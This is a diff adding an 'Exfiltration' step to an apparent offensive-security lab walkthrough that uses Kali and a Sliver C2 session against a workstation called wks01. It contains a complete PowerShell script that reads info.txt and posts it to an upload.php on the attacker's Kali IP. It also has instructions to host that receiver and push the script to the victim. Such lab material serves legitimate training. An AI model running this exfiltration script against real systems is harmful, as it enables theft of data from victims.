@@ -215,4 +215,60 @@ NOTE: the last command kept failing for some reason, and I couldn't figure out w
 
 See last two screenshots.
 
+## 2.2. Exfiltration
 
+Back on kali, create a file ```/home/champuser/Public/upload.ps1```
+
+![image](https://github.com/user-attachments/assets/f46f6bf9-22a0-4249-b711-7fab3643b04e)
+
+and add all of the following text:
+
+```
+# upload file with form-data to a URL using powershell
+# this works with binary files, no conversion happens to the file
+#
+# this can be used to deploy files on Appveryor
+
+$File='info.txt';
+$FilePath = Get-Item -Path $File;
+$URL = "http://<KALI_IP_ADDRESS>/upload.php";
+
+$fileBytes = [System.IO.File]::ReadAllBytes($FilePath);
+$fileEnc = [System.Text.Encoding]::GetEncoding('iso-8859-1').GetString($fileBytes);
+$boundary = [System.Guid]::NewGuid().ToString(); 
+$EOL = "`r`n";
+
+$bodyLines = ( 
+    "--$boundary",
+    "Content-Disposition: form-data; name=`"file`"; filename=`"$File`"",
+    "Content-Type: application/octet-stream",
+    "",
+    $fileEnc,
+    "--$boundary",
+    "Content-Disposition: form-data; name=`"filename`"",
+    "",
+    $File,
+    "--$boundary",
+    "Content-Disposition: form-data; name=`"apikey`"",
+    "",
+    "abcd",
+    "--$boundary--",
+    "" 
+) -join $EOL
+
+Invoke-RestMethod -Uri $URL -Method Post -ContentType "multipart/form-data; boundary=`"$boundary`"" -Body $bodyLines
+```
+
+Make sure you add your own IP address here:
+
+![image](https://github.com/user-attachments/assets/3392866b-a8eb-4ab5-a44f-f96ff8b618bb)
+
+Now download ```upload.php``` from here: https://drive.google.com/file/d/1tc0ri-kCPZn8LfebVyIQLgaTjJo3pb9o/view
+
+![image](https://github.com/user-attachments/assets/6b178dd7-20f5-4d5c-a367-f0f114a1e605)
+
+move it to ```/var/www/html```
+
+![image](https://github.com/user-attachments/assets/e19eb116-0fc8-4daa-b848-4956f07254db)
+
+Back in the **sliver-client** session, upload ```upload.ps1``` to **wks01** with ```upload '/home/champuser/Public/upload.ps1` `C:\Users\Public\Documents\up.ps1````
